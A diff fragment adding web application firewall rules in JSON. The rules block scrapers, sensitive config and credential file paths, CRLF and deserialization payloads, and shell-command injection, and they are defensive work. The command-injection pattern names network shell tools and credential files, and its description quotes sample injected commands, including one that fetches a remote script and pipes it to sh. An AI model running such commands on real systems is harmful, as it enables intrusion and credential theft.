+      "name": "Malicious Bot — Scraper / Harvester",
+      "category": "bot",
+      "severity": "low",
+      "action": "block",
+      "enable": true,
+      "priority": 40,
+      "matcher": {
+        "UserAgent": {
+          "operator": "≈",
+          "value": "(?i:(?:dataforseo|ccbot|mauibot|claudebot|brightbot|scrapy))"
+        }
+      },
+      "description": "Blocks known AI/SEO scrapers and harvesters. Generic HTTP tool UAs (curl, wget, python-requests, go-http-client) are intentionally NOT blocked by default to avoid breaking health checks, CI, and service-to-service calls.",
+      "tags": [],
+      "version": 2,
+      "created_at": "2026-06-29T04:48:04Z",
+      "updated_at": "2026-10-11T10:45:00Z",
+      "created_by": "system"
+    },
+    {
+      "id": "vn_brute_0018",
+      "name": "Brute Force — Login Path Protection",
+      "category": "brute",
+      "severity": "high",
+      "action": "log",
+      "enable": true,
+      "priority": 20,
+      "matcher": {
+        "URI": {
+          "operator": "≈",
+          "value": "(?:/login|/signin|/auth|/wp-login|/log-in|/admin|/administrator|/oauth/token)(?:[/?#.]|$)"
+        }
+      },
+      "description": "Monitors login endpoints for brute force attempts; rate-limit recommended",
+      "tags": [
+        "brute",
+        "rate-limit"
+      ],
+      "version": 3,
+      "created_at": "2026-06-29T04:48:04Z",
+      "updated_at": "2026-10-12T06:14:50Z",
+      "created_by": "system"
+    },
+    {
+      "id": "vn_spam_0019",
+      "name": "Spam Referrer — Known Spam Domains",
+      "category": "spam",
+      "severity": "low",
+      "action": "log",
+      "enable": true,
+      "priority": 40,
+      "matcher": {
+        "Referer": {
+          "operator": "≈",
+          "value": "(?:https?:)?//[^/\\s]*(?:shoes-online|pills|casino|viagra|cialis)[^/\\s]*"
+        }
+      },
+      "description": "Logs requests with known spam referrer domains (does not block)",
+      "tags": [],
+      "version": 5,
+      "created_at": "2026-06-29T04:48:04Z",
+      "updated_at": "2026-10-13T07:25:34Z",
+      "created_by": "system"
+    },
+    {
+      "id": "vn_custom_0020",
+      "name": "Sensitive Files — Environment & Config",
+      "category": "custom",
+      "severity": "medium",
+      "action": "block",
+      "enable": true,
+      "priority": 30,
+      "matcher": {
+        "URI": {
+          "operator": "≈",
+          "value": "/(?:\\.env|\\.git(?:/|$)|\\.svn/entries|\\.DS_Store|credentials\\.(?:json|ya?ml|txt|bak|csv|conf|ini|env|pem|key|p12|inc|php)|wp-config\\.php|config\\.php|config\\.inc|web\\.config|appsettings\\.[a-z]+\\.json|\\.npmrc|\\.netrc|\\.pgpass|\\.dockercfg|\\.my\\.cnf|\\.user\\.ini|id_rsa|authorized_keys|ntuser\\.dat|\\.ssh/|\\.aws/|\\.kube/config|\\.docker/config\\.json)|\\.(?:bak|old|save|swp|tar\\.gz|sql\\.gz|htaccess|htpasswd|bash_history|ssh)$"
+        }
+      },
+      "description": "Blocks access to sensitive config, VCS, and backup files (.env, any /.git/ path incl. HEAD/config/index, credentials.*, *.bak/*.old/*.swp/*.tar.gz/*.sql.gz/.htaccess/.htpasswd, etc.). Extension list is deliberately narrow (backup/sensitive suffixes only) so that legitimate downloads (.zip/.yaml/.log/… ) on distribution or docs sites are not blocked.",
+      "tags": [],
+      "version": 6,
+      "created_at": "2026-06-29T04:48:04Z",
+      "updated_at": "2026-10-12T06:14:50Z",
+      "created_by": "system"
+    },
+    {
+      "id": "vn_crlf_0022",
+      "name": "CRLF Injection — Response Splitting",
+      "category": "crlf",
+      "severity": "high",
+      "action": "block",
+      "enable": true,
+      "priority": 20,
+      "matcher": {
+        "Args": {
+          "name_operator": "*",
+          "operator": "≈",
+          "value": "[\\r\\n]+\\s*(?:set-cookie|location|content-length|content-type|refresh|x-forwarded)"
+        }
+      },
+      "description": "Detects CRLF sequences followed by header names in parameters (HTTP response splitting / header injection)",
+      "tags": [
+        "crlf"
+      ],
+      "version": 1,
+      "created_at": "2026-10-12T06:14:50Z",
+      "updated_at": "2026-10-12T06:14:50Z",
+      "created_by": "system"
+    },
+    {
+      "id": "vn_deser_0023",
+      "name": "Insecure Deserialization — Java/PHP Serialized Payloads",
+      "category": "deserialization",
+      "severity": "high",
+      "action": "log",
+      "enable": true,
+      "priority": 20,
+      "matcher": {
+        "Args": {
+          "name_operator": "*",
+          "operator": "≈",
+          "value": "(?:^|[^A-Za-z0-9+/=])rO0AB[A-Za-z0-9+/=]{8,}|\\b(?:O|C):\\d+:\""
+        }
+      },
+      "description": "Detects Java serialized objects (base64 rO0AB magic) and PHP object-injection payloads (O:N:\"...\"). Logged by default; flip to block if the application never accepts serialized data.",
+      "tags": [
+        "deserialization"
+      ],
+      "version": 1,
+      "created_at": "2026-10-12T06:14:50Z",
+      "updated_at": "2026-10-12T06:14:50Z",
+      "created_by": "system"
+    },
+    {
+      "id": "vn_method_0024",
+      "name": "Dangerous HTTP Methods (TRACE/TRACK/DEBUG)",
+      "category": "scanner",
+      "severity": "medium",
+      "action": "block",
+      "enable": true,
+      "priority": 30,
+      "matcher": {
+        "Method": {
+          "operator": "≈",
+          "value": "(?i)^(?:trace|track|debug)$"
+        }
+      },
+      "description": "Blocks TRACE/TRACK/DEBUG (Cross-Site Tracing); no legitimate browser traffic uses them",
+      "tags": [
+        "method"
+      ],
+      "version": 1,
+      "created_at": "2026-10-12T06:14:50Z",
+      "updated_at": "2026-10-12T06:14:50Z",
+      "created_by": "system"
+    },
+    {
+      "id": "vn_rce_0025",
+      "name": "Remote Command Execution — Path-Guarded Commands (log-only)",
+      "category": "rce",
+      "severity": "high",
+      "action": "log",
+      "enable": true,
+      "priority": 40,
+      "matcher": {
+        "Composite": {
+          "operator": "AND",
+          "conditions": [
+            {
+              "Composite": {
+                "operator": "NOT",
+                "conditions": [
+                  {
+                    "URI": {
+                      "operator": "≈",
+                      "value": "(?i)^/(?:phpmyadmin|phpminiadmin|adminer)(?:\\.php)?(?:/|$)"
+                    }
+                  }
+                ]
+              }
+            },
+            {
+              "Args": {
+                "name_operator": "*",
+                "operator": "≈",
+                "value": "(?:\\|{1,2}|&&?|;|`|\\$\\(|\\$\\{)\\s*(?:(?:rm|cp|mv|chmod|chown|dd|mkfs|ssh|scp|nc|ncat|netcat|socat|tftp|telnet|ftp|mount|umount|crontab|nohup|pkill|base64|openssl|cmd|powershell|bash|sh|zsh|python[0-9.]*|perl|ruby|php[0-9.]*|node|lua|gcc|make|eval|exec|system|wget|curl|cat|head|tail|touch|env|printenv|ps|df|kill|ping|dig|nslookup|whois|traceroute|netstat|ifconfig|route)\\b(?!\\s*(?:the|is|an|of|to|and|or|in|on|at|for|with|like|this|that|these|those|it|my|your|our|some|all|here|there|when|then|what|which|who|how|not|no|yes|from|into|about|after|before|first|next|now|just|also|more|new|need|use|will|should|would|can|be|do|you|we|but|so|as|by)\\b)\\s*(?:[-/(\\[@]\\S*|\\S*/\\S*|\\S*@\\S*|\\S*\\.[A-Za-z]\\S*|\\S+\\s+[-/(\\[@]\\S*|\\d{1,3}(?:\\.\\d{1,3}){2,}|[A-Za-z][\\w-]*\\d(?![A-Za-z])|(?:passwd|shadow|id_rsa|secrets?|credentials?|tokens?)(?![A-Za-z]))|(?:ls|id|whoami|uname|hostname|pwd)\\b(?!\\s*(?:the|is|an|of|to|and|or|in|on|at|for|with|like|this|that|these|those|it|my|your|our|some|all|here|there|when|then|what|which|who|how|not|no|yes|from|into|about|after|before|first|next|now|just|also|more|new|need|use|will|should|would|can|be|do|you|we|but|so|as|by)\\b)(?:\\s*(?:[-/(\\[@]\\S*|\\S*/\\S*|\\S*@\\S*|\\S*\\.[A-Za-z]\\S*|\\S+\\s+[-/(\\[@]\\S*|\\d{1,3}(?:\\.\\d{1,3}){2,}|[A-Za-z][\\w-]*\\d(?![A-Za-z])|(?:passwd|shadow|id_rsa|secrets?|credentials?|tokens?)(?![A-Za-z]))|(?:\\s*$|[\\x60;|&)}\\]]|[^\\x00-\\x7f])))"
+              }
+            }
+          ]
+        }
+      },
+      "description": "Logs shell commands (full command list incl. rm/ssh/nc, path/flag/URL/@host/sensitive-word arguments, bare recon commands) anywhere in the value — observe-only companion of vn_rce_0007. Data-URI/CSV shapes and filler/CJK prose stay out; rare jpeg/svg data URIs may log. v19: separator set extended with '&', '&&' and '||' to match vn_rce_0007 — '&&cat /etc/passwd' and '&&wget http://x/y.sh|sh' previously matched neither tier.",
+      "tags": [],
+      "version": 3,
+      "created_at": "2026-10-13T08:32:06Z",
+      "updated_at": "2026-10-14T02:20:00Z",
+      "created_by": "system"
+    },
+    {
+      "id": "vn_bot_0026",
+      "name": "Malicious Bot — HTTP client library on static hot paths",
+      "category": "bot",
+      "severity": "low",
+      "action": "block",
+      "enable": true,
+      "priority": 41,
+      "matcher": {
+        "Composite": {
+          "operator": "AND",
+          "conditions": [
+            {
+              "UserAgent": {
+                "operator": "≈",
+                "value": "(?i:(?:go-http-client|python-requests|curl|wget))"
+              }
+            },
+            {
+              "URI": {
+                "operator": "≈",
+                "value": "(?i:(?:/favicon\\.ico$|/wp-content/uploads/))"
+              }
+            }
+          ]
+        }
+      },
+      "description": "阻断脚本工具对热点静态文件（favicon.ico、wp-content/uploads）的批量抓取。必须同时命中工具 UA 与热点路径，正常浏览器访问不受影响；对 /health、/api 等路径的 Go 健康检查也不会误伤。应对多 IP 轮换刷单一文件场景，配合 hotspot_flood 频率模板（key=uri）使用。",
+      "tags": [
+        "cc",
+        "bot",
+        "hotspot"
+      ],
+      "version": 1,
+      "created_at": "2026-11-26T00:00:00Z",
+      "updated_at": "2026-11-26T00:00:00Z",
+      "created_by": "system"
+    }
+  ]
+}
